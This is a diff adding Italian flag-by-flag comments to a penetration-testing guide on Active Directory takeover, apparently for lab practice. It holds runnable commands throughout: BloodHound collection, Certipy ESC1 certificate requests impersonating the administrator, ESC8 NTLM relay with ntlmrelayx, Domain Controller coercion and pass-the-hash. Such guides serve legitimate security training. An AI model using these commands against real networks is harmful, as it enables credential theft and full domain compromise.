@@ -687,6 +687,13 @@ Una volta ottenuto un utente di dominio, l'obiettivo è acquisire il controllo d
 ```bash
 # 1. Raccolta dati AD da Kali senza far scattare allarmi
 #> Raccoglie tutto il dominio (utenti, gruppi, ACL, sessioni) in uno zip: è la mappa su cui pianificare l'attacco
+#- bloodhound-python : collector BloodHound in Python (da Linux, nessun binario sul target)
+#- -u $USER -p $PASS : credenziali di dominio valide
+#- -d $DOMAIN : nome del dominio
+#- -dc dc.$DOMAIN : FQDN del Domain Controller
+#- -c All : raccoglie tutte le categorie di dati (collection method)
+#- --zip : comprime i JSON risultanti in un unico zip da caricare
+#- -ns $IP : name server DNS da usare (tipicamente l'IP del DC)
 bloodhound-python -u $USER -p $PASS -d $DOMAIN -dc dc.$DOMAIN -c All --zip -ns $IP
 
 # 2. Avvia Neo4j e BloodHound sulla tua macchina Kali:
@@ -707,6 +714,11 @@ bloodhound &
 ```bash
 # 1. Enumerazione Vulnerabilità ADCS (Trova template vulnerabili ESC1, ESC2, ESC3, ESC4, ESC8):
 #> Scansiona i template di certificato per misconfigurazioni (ESC1-ESC8): spesso la via più pulita e stabile a Domain Admin
+#- certipy find : modulo di enumerazione ADCS di Certipy
+#- -u $USER@$DOMAIN -p $PASS : credenziali (formato user@dominio)
+#- -dc-ip $DC_IP : IP del Domain Controller
+#- -vulnerable : mostra solo i template con misconfigurazioni sfruttabili
+#- -stdout : stampa il risultato a schermo invece di salvarlo su file
 certipy find -u $USER@$DOMAIN -p $PASS -dc-ip $DC_IP -vulnerable -stdout
 ```
 
@@ -714,10 +726,19 @@ certipy find -u $USER@$DOMAIN -p $PASS -dc-ip $DC_IP -vulnerable -stdout
 ```bash
 # 1. Richiesta certificato impersonando il Domain Administrator:
 #> Su template ESC1 richiedi un certificato indicando un UPN altrui (administrator): il certificato ti identificherà come lui
+#- certipy req : richiede l'emissione di un certificato
+#- -u/-p : credenziali dell'utente a basso privilegio
+#- -ca <CA_NAME> : nome della Certificate Authority che emette
+#- -target dc.$DOMAIN : host della CA/enrollment
+#- -template <VULN_TEMPLATE> : template vulnerabile (ESC1)
+#- -upn administrator@$DOMAIN : UPN da impersonare (il template ESC1 lo permette)
 certipy req -u $USER@$DOMAIN -p $PASS -ca <CA_NAME> -target dc.$DOMAIN -template <VULN_TEMPLATE> -upn administrator@$DOMAIN
 
 # 2. Richiesta TGT Kerberos con il certificato ottenuto (.pfx) e recupero hash NTLM:
 #> Il certificato dà TGT e hash NTLM dell'Administrator via PKINIT: poi entri in Pass-the-Hash con evil-winrm
+#- certipy auth : autentica via PKINIT usando un certificato
+#- -pfx administrator.pfx : certificato+chiave ottenuti al passo 1
+#- -dc-ip $DC_IP : IP del Domain Controller (restituisce TGT e hash NTLM)
 certipy auth -pfx administrator.pfx -dc-ip $DC_IP
 # Ottieni l'NTLM Hash dell'Administrator e connettiti con Evil-WinRM:
 #> Con l'hash NTLM appena ottenuto accedi in Pass-the-Hash come Administrator: Domain Admin raggiunto
@@ -730,10 +751,19 @@ Se la CA espone l'interfaccia HTTP `/certsrv/` senza protezione EPA (Extended Pr
 ```bash
 # 1. Su Kali avvia il server di relay verso l'endpoint Web Enrollment della CA:
 #> ESC8: resti in ascolto e inoltri l'autenticazione in arrivo alla CA web per farti rilasciare un certificato a nome della vittima
+#- impacket-ntlmrelayx : relay di autenticazione NTLM
+#- -t http://ca.../certfnsh.asp : target del relay (endpoint web enrollment della CA)
+#- -smb2support : accetta connessioni SMB2/3 in entrata
+#- --adcs : modalità ADCS (richiede un certificato tramite il relay)
+#- --template DomainController : template di certificato da richiedere
 impacket-ntlmrelayx -t http://ca.$DOMAIN/certsrv/certfnsh.asp -smb2support --adcs --template DomainController
 
 # 2. Forza l'autenticazione del Domain Controller verso Kali (PetitPotam / SpoolSample):
 #> Costringi il DC a connettersi a te (coercion): il relay userà la sua identità per ottenere un certificato come DC$
+#- CoerceAuthentication.py : script di coercion (forza il DC ad autenticarsi)
+#- -u/-p/-d : credenziali e dominio
+#- $TUN0 : il tuo IP (dove il DC si collegherà → ntlmrelayx)
+#- $DC_IP : IP del Domain Controller da costringere
 python3 CoerceAuthentication.py -u $USER -p $PASS -d $DOMAIN $TUN0 $DC_IP
 
 # 3. ntlmrelayx genera il certificato in base64 del Domain Controller; autenticati:
